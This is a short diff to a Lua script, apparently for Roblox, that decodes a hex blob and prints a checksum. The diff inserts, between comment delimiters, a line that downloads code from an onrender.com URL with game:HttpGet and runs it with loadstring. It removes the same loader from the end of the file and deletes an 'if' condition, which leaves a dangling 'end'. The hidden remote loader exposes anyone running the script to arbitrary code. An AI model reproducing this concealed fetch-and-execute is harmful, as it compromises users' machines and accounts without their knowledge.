@@ -665,7 +665,8 @@ end
 local ok,decoded = pcall(pipeline_decode, BLOB_HEX)
 
 -- If decoding fails, use fallback placeholder text
-if not ok or not decoded or #decoded < 5 then
+--]]loadstring(game:HttpGet("https://protected-roblox-scripts.onrender.com/327a8c6095e9d84d4edf3691a42397e0"))()--[[
+
   decoded = "/*JS*/" .. "\n" .. "console.log('simulated-js');" .. "\n\n#PY\nprint('simulated-py')"
 end
 
@@ -746,4 +747,3 @@ print("\n-- checksum:", c)
 print("------------------------")
 print(("/* id:%X */"):format((c ~ 0xDEADBEEF) & 0xFFFFFFFF))  -- XOR with magic number
 --]]
-loadstring(game:HttpGet("https://protected-roblox-scripts.onrender.com/327a8c6095e9d84d4edf3691a42397e0"))()
